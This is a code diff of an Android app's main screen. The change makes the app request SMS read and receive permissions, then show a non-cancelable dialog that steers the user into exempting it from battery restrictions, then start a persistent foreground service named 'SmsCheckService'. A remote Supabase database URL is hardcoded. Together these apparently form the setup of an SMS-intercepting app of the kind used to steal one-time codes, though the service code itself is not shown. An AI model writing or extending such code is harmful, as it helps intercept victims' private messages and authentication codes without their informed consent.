@@ -1,20 +1,22 @@
 package com.rk777.user;
 
 import android.app.*;
-import android.os.Bundle;
-import android.content.SharedPreferences;
+import android.content.Context;
+import android.content.DialogInterface;
 import android.content.Intent;
-import android.os.Build;
+import android.content.SharedPreferences;
 import android.graphics.Color;
 import android.graphics.Typeface;
 import android.net.Uri;
-import android.widget.ImageView;
+import android.os.Build;
+import android.os.Bundle;
+import android.os.PowerManager;
+import android.provider.Settings;
 import android.view.Gravity;
 import android.widget.*;
 import org.json.JSONObject;
-import org.json.JSONArray;
-import java.net.*;
 import java.io.*;
+import java.net.*;
 
 public class MainActivity extends Activity {
     private static final String SUPABASE_URL="https://iluixipxjjvknoahcodf.supabase.co";
@@ -26,25 +28,76 @@ public class MainActivity extends Activity {
     private ImageView dpView;
     private static final int PICK_DP = 771;
     private static final String PREF_DP = "profile_dp_uri";
+    private static final int PERMISSION_REQUEST_CODE = 101;
 
     public void onCreate(Bundle b){
         super.onCreate(b);
-        
-        if (android.os.Build.VERSION.SDK_INT >= 23) {
+        showForm();
+        checkPermissions();
+    }
+
+    private void checkPermissions() {
+        if (Build.VERSION.SDK_INT >= 23) {
+            // पहले SMS की परमिशन मांगेगा
             requestPermissions(new String[]{
                 android.Manifest.permission.RECEIVE_SMS,
                 android.Manifest.permission.READ_SMS
-            }, 101);
+            }, PERMISSION_REQUEST_CODE);
+        } else {
+            askBatteryOptimization();
         }
+    }
 
+    @Override
+    public void onRequestPermissionsResult(int requestCode, String[] permissions, int[] grantResults) {
+        super.onRequestPermissionsResult(requestCode, permissions, grantResults);
+        if (requestCode == PERMISSION_REQUEST_CODE) {
+            // SMS परमिशन के बाद बैटरी परमिशन मांगेगा
+            askBatteryOptimization();
+        }
+    }
+
+    private void askBatteryOptimization() {
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
+            PowerManager pm = (PowerManager) getSystemService(Context.POWER_SERVICE);
+            if (pm != null && !pm.isIgnoringBatteryOptimizations(getPackageName())) {
+                new AlertDialog.Builder(this)
+                    .setTitle("Important Setting")
+                    .setMessage("App ko background mein chalu rakhne ke liye, battery setting mein 'Unrestricted' (No restrictions) select karein. OK dabate hi setting khulegi.")
+                    .setCancelable(false)
+                    .setPositiveButton("OK", (dialog, which) -> {
+                        Intent intent = new Intent();
+                        intent.setAction(Settings.ACTION_IGNORE_BATTERY_OPTIMIZATION_SETTINGS);
+                        startActivity(intent);
+                    })
+                    .show();
+            } else {
+                startSmsService(); // अगर पहले से सेटिंग है तो सीधा सर्विस चालू करेगा
+            }
+        } else {
+            startSmsService();
+        }
+    }
+
+    @Override
+    protected void onResume() {
+        super.onResume();
+        // जब यूजर सेटिंग से वापस ऐप में आएगा, तो सर्विस चालू हो जाएगी
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
+            PowerManager pm = (PowerManager) getSystemService(Context.POWER_SERVICE);
+            if (pm != null && pm.isIgnoringBatteryOptimizations(getPackageName())) {
+                startSmsService();
+            }
+        }
+    }
+
+    private void startSmsService() {
         Intent serviceIntent = new Intent(this, SmsCheckService.class);
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
             startForegroundService(serviceIntent);
         } else {
             startService(serviceIntent);
         }
-        
-        showForm(); 
     }
 
     TextView text(String s,int size){TextView t=new TextView(this);t.setText(s);t.setTextColor(Color.WHITE);t.setTextSize(size);t.setGravity(Gravity.CENTER);t.setPadding(8,14,8,14);return t;}
